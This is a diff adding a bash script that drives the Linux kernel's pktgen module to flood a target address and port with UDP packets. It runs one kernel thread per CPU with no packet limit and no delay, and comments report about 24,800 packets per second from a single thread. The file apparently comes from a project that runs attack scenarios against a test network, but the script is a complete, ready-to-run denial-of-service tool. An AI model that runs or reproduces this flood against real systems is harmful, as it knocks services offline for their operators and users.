@@ -1,0 +1,86 @@
+#!/bin/bash
+# In-kernel packet generator flood, one pktgen thread per attacker CPU.
+#
+# attack_max_flood (this session, earlier) found hping3 itself was never
+# the bottleneck once host CPU contention was removed, so a user-space
+# generator doing one syscall per packet was never going to be the
+# limiting factor either way: pktgen runs entirely in kernel threads
+# (kpktgend_N, one per CPU already present once the module is loaded),
+# avoiding that per-packet syscall cost and reaching roughly 5x the pps
+# of the hping3 workers this project already had, from the same 2 vCPUs
+# (measured in this session: ~24,800 pps / 287 Mbit/s from a single
+# thread alone).
+#
+# Usage: ./attack_pktgen [targets_file] [source_ips_file] [duration_seconds]
+# source_ips_file is accepted for a consistent interface with every other
+# scenario script but unused: pktgen packets carry the attacker's own
+# source address, not a spoofed one from the pool.
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+DURATION="${3:-150}"
+PGCTRL=/proc/net/pktgen/pgctrl
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+target="${TARGETS[0]}"
+dst_ip="${target%%:*}"
+dst_port="${target##*:}"
+
+dst_mac="$(ip -o route get "$dst_ip" 2>/dev/null | grep -oE '([0-9a-f]{2}:){5}[0-9a-f]{2}' | head -1)"
+if [ -z "$dst_mac" ]; then
+    gw="$(ip -o route get "$dst_ip" 2>/dev/null | grep -oP 'via \K[0-9.]+')"
+    dst_mac="$(ip neigh show "$gw" 2>/dev/null | grep -oE '([0-9a-f]{2}:){5}[0-9a-f]{2}' | head -1)"
+fi
+if [ -z "$dst_mac" ]; then
+    echo "attack_pktgen: could not resolve a next-hop MAC for $dst_ip, aborting" >&2
+    exit 1
+fi
+
+modprobe pktgen 2>/dev/null || true
+pgset() { echo "$2" > "/proc/net/pktgen/$1"; }
+
+threads=()
+for f in /proc/net/pktgen/kpktgend_*; do
+    threads+=("$(basename "$f")")
+done
+[ "${#threads[@]}" -eq 0 ] && { echo "attack_pktgen: pktgen module not available" >&2; exit 1; }
+
+for t in "${threads[@]}"; do
+    pgset "$t" "rem_device_all"
+done
+i=0
+devs=()
+for t in "${threads[@]}"; do
+    dev="eth0@${i}"
+    pgset "$t" "add_device $dev"
+    devs+=("$dev")
+    i=$((i + 1))
+done
+
+for dev in "${devs[@]}"; do
+    pgset "$dev" "count 0"
+    pgset "$dev" "clone_skb 0"
+    pgset "$dev" "pkt_size 1450"
+    pgset "$dev" "delay 0"
+    pgset "$dev" "dst_mac $dst_mac"
+    pgset "$dev" "dst $dst_ip"
+    pgset "$dev" "flag UDPSRC_RND"
+    pgset "$dev" "udp_src_min 1024"
+    pgset "$dev" "udp_src_max 65000"
+    pgset "$dev" "udp_dst_min $dst_port"
+    pgset "$dev" "udp_dst_max $dst_port"
+done
+
+echo "pktgen: ${#devs[@]} kernel thread(s) flooding ${dst_ip}:${dst_port} for ${DURATION}s"
+echo start > "$PGCTRL" &
+PGPID=$!
+sleep "$DURATION"
+echo stop > "$PGCTRL" 2>/dev/null || true
+wait "$PGPID" 2>/dev/null || true
+for dev in "${devs[@]}"; do
+    cat "/proc/net/pktgen/$dev" 2>/dev/null | grep -E "pkts-sofar|pps"
+done
+for t in "${threads[@]}"; do
+    pgset "$t" "rem_device_all"
+done
+echo "Done."
